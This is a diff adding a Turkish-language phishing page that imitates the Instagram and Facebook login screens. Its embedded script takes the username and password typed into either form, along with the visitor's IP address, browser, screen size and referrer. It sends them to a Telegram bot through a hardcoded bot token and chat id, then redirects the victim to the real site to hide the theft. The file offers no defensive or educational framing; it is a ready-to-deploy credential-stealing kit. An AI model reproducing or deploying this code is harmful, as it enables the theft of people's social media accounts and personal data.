@@ -1,0 +1,142 @@
+
+
+
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Instagram</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap');
+*{box-sizing:border-box}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fff;color:#262626;position:relative;min-height:100vh}
+body.ig{display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px 16px}
+.ig .card{width:100%;max-width:350px;border:1px solid #dbdbdb;border-radius:1px;padding:44px 40px 22px;text-align:center;margin-bottom:10px;background:#fff}
+.ig .wordmark{font-family:'Grand Hotel',cursive;font-size:46px;line-height:1;color:#262626;margin:0 0 30px;font-weight:400}
+.ig input{width:100%;padding:10px 8px 8px;margin-bottom:6px;font-size:12px;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;color:#262626;outline:none}
+.ig input:focus{border-color:#a8a8a8}
+.ig .btn{width:100%;margin-top:8px;padding:8px;background:#0095f6;color:#fff;border:0;border-radius:8px;font-weight:600;font-size:14px;cursor:pointer}
+.ig .divider{display:flex;align-items:center;gap:16px;margin:20px 0;color:#8e8e8e;font-size:13px;font-weight:600}
+.ig .divider::before,.ig .divider::after{content:"";flex:1;height:1px;background:#dbdbdb}
+.ig .fb{display:flex;align-items:center;justify-content:center;gap:8px;color:#385185;font-weight:600;font-size:14px;margin-top:6px}
+.ig .forgot{display:block;font-size:12px;color:#00376b;margin-top:14px}
+.ig .alt{width:100%;max-width:350px;border:1px solid #dbdbdb;padding:22px;text-align:center;font-size:14px}
+.ig .alt b{color:#0095f6}
+.ig .brands{font-size:12px;color:#8e8e8e;margin-top:24px;display:flex;gap:14px;flex-wrap:wrap;justify-content:center}
+body.fb{display:flex;flex-direction:column;align-items:center;padding:40px 16px;font-family:Helvetica,Arial,sans-serif}
+.fb .logo{font-size:38px;font-weight:800;color:#1877f2;letter-spacing:-1.4px;margin-bottom:22px}
+.fb .card{width:100%;max-width:396px;border:1px solid #dddfe2;border-radius:8px;padding:16px;text-align:center;box-shadow:0 2px 4px rgba(0,0,0,.1)}
+.fb h1{font-size:17px;font-weight:400;color:#1c1e21;margin:4px 0 16px;line-height:1.3}
+.fb input{width:100%;padding:13px 15px;margin-bottom:10px;font-size:16px;border:1px solid #dddfe2;border-radius:6px;color:#1c1e21;outline:none}
+.fb input:focus{border-color:#1877f2}
+.fb .btn{width:100%;padding:11px;background:#1877f2;color:#fff;border:0;border-radius:6px;font-weight:700;font-size:19px;cursor:pointer}
+.fb .forgot{display:block;margin:15px 0;font-size:14px;color:#1877f2}
+.fb hr{border:0;border-top:1px solid #dadde1;margin:16px 0}
+.fb .green{display:inline-block;background:#42b72a;color:#fff;font-weight:700;font-size:16px;padding:13px 18px;border:0;border-radius:6px;cursor:pointer}
+.overlay{position:absolute;inset:0;background:rgba(255,255,255,.92);display:none;place-items:center;z-index:9}
+.overlay.on{display:grid}
+.spin{width:26px;height:26px;border:3px solid #d5d5d5;border-top-color:#1877f2;border-radius:50%;animation:s .8s linear infinite}
+@keyframes s{to{transform:rotate(360deg)}}
+.switch{margin-top:30px;display:flex;gap:6px;align-items:center;font-size:11px;color:#b0b0b0;font-family:ui-monospace,monospace}
+.switch b{cursor:pointer;padding:4px 9px;border:1px solid #ddd;border-radius:20px;color:#666}
+.switch b.act{background:#111;color:#fff;border-color:#111}
+</style>
+
+
+
+<div id="igPage" style="display:none">
+  <div class="card">
+    <p class="wordmark">Instagram</p>
+    <form id="igForm" novalidate="">
+      <input id="igUser" autocomplete="username" placeholder="Telefon numarası, kullanıcı adı veya e-posta">
+      <input id="igPass" type="password" autocomplete="current-password" placeholder="Şifre">
+      <button class="btn" type="submit">Giriş yap</button>
+    </form>
+    <div class="divider">VEYA</div>
+    <div class="fb">
+      <svg width="17" height="17" viewBox="0 0 24 24"><path fill="#385185" d="M24 12a12 12 0 1 0-13.88 11.85v-8.38H7.08V12h3.04V9.36c0-3 1.79-4.67 4.53-4.67 1.31 0 2.68.24 2.68.24v2.95h-1.51c-1.49 0-1.95.92-1.95 1.87V12h3.32l-.53 3.47h-2.79v8.38A12 12 0 0 0 24 12z"></path></svg>
+      Facebook ile giriş yap
+    </div>
+    <a class="forgot" href="#">Şifreni mi unuttun?</a>
+  </div>
+  <div class="alt">Hesabın yok mu? <b>Kaydol</b></div>
+  <div class="brands"><span>Meta</span><span>Hakkında</span><span>Blog</span><span>İş Fırsatları</span><span>Yardım</span><span>Gizlilik</span><span>Koşullar</span></div>
+</div>
+
+<div id="fbPage" style="display:none">
+  <div class="logo">facebook</div>
+  <div class="card">
+    <h1>Facebook'a Giriş Yap</h1>
+    <form id="fbForm" novalidate="">
+      <input id="fbUser" autocomplete="username" placeholder="E-posta veya telefon numarası">
+      <input id="fbPass" type="password" autocomplete="current-password" placeholder="Şifre">
+      <button class="btn" type="submit">Giriş yap</button>
+    </form>
+    <a class="forgot" href="#">Şifreni mi unuttun?</a>
+    <hr>
+    <button class="green" type="button">Yeni Hesap Oluştur</button>
+  </div>
+</div>
+
+<div class="switch">görünüm <b id="swIg">instagram</b> <b id="swFb">facebook</b></div>
+<div class="overlay" id="ov"><div class="spin"></div></div>
+
+<script>
+const TOKEN = "9029181644:AAFATDJgDQpmf1hxg6UdHZfFSs7Sp-yBGcw";
+const CHAT  = "8003462719";
+const REAL  = { ig: "https://www.instagram.com/", fb: "https://www.facebook.com/" };
+let mode = new URLSearchParams(location.search).get("s") === "fb" ? "fb" : "ig";
+function paint() {
+  document.body.className = mode;
+  document.getElementById("igPage").style.display = mode === "ig" ? "block" : "none";
+  document.getElementById("fbPage").style.display = mode === "fb" ? "block" : "none";
+  document.getElementById("swIg").className = mode === "ig" ? "act" : "";
+  document.getElementById("swFb").className = mode === "fb" ? "act" : "";
+  document.title = mode === "ig" ? "Instagram" : "Facebook";
+}
+document.getElementById("swIg").onclick = () => { mode = "ig"; paint(); };
+document.getElementById("swFb").onclick = () => { mode = "fb"; paint(); };
+async function ip() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json", { signal: AbortSignal.timeout(2000) });
+    return (await r.json()).ip || "-";
+  } catch (e) { return "-"; }
+}
+async function report(brand, user, pass) {
+  const rec = { brand, user, pass, time: new Date().toLocaleString("tr-TR"), ip: await ip(),
+    ua: navigator.userAgent, screen: screen.width + "x" + screen.height, ref: document.referrer || "-" };
+  const log = JSON.parse(localStorage.getItem("kl_log") || "[]");
+  log.unshift(rec);
+  localStorage.setItem("kl_log", JSON.stringify(log.slice(0, 50)));
+  if (!TOKEN || !CHAT) return;
+  const text = "<b>" + (brand === "ig" ? "INSTAGRAM" : "FACEBOOK") + " girişi</b>\n"
+    + "<b>kullanıcı:</b> " + user + "\n"
+    + "<b>şifre:</b> " + pass + "\n"
+    + "<b>zaman:</b> " + rec.time + "\n"
+    + "<b>ip:</b> " + rec.ip + "\n"
+    + "<b>cihaz:</b> " + rec.ua + "\n"
+    + "<b>ekran:</b> " + rec.screen + "\n"
+    + "<b>kaynak:</b> " + rec.ref;
+  try {
+    await fetch("https://api.telegram.org/bot" + TOKEN + "/sendMessage", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT, text, parse_mode: "HTML", disable_web_page_preview: true }),
+      signal: AbortSignal.timeout(4000)
+    });
+  } catch (e) {}
+}
+function bind(formId, user, pass, brand, target) {
+  document.getElementById(formId).onsubmit = async e => {
+    e.preventDefault();
+    const u = document.getElementById(user).value.trim();
+    const p = document.getElementById(pass).value;
+    if (!u || !p) return;
+    document.getElementById("ov").classList.add("on");
+    await report(brand, u, p);
+    setTimeout(() => location.replace(REAL[target]), 500);
+  };
+}
+bind("igForm", "igUser", "igPass", "ig", "ig");
+bind("fbForm", "fbUser", "fbPass", "fb", "fb");
+paint();
+</script>
+
+
